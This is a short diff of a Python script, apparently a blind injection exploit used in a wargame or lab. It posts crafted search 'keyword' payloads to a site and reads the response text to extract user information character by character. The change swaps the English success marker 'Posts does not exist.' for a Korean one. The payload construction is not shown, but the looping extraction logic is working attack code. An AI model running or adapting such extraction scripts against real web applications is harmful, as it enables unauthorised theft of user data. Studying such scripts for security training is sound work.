@@ -20,7 +20,7 @@ def check_res(user_info):
   data_res = {"search_type": "all", "keyword": payload_res}
   response_res = requests.post(url, data=data_res)
 
-  if "Posts does not exist." in response_res.text:
+  if "조건에 만족하는 문장 사용" in response_res.text:
     print("[+] 올바른 페이로드 입니다.")
     print("=" * 65)
   else:
@@ -55,7 +55,7 @@ for i in range(1, info_len + 1):
     
     response = requests.post(url, data=data)
     
-    if "Posts does not exist." in response.text:
+    if "조건에 만족하는 문장 사용" in response.text:
       user_info += alb
       print(f"[*] 유저정보 {i}번째 자리 출력: {user_info}")
       break
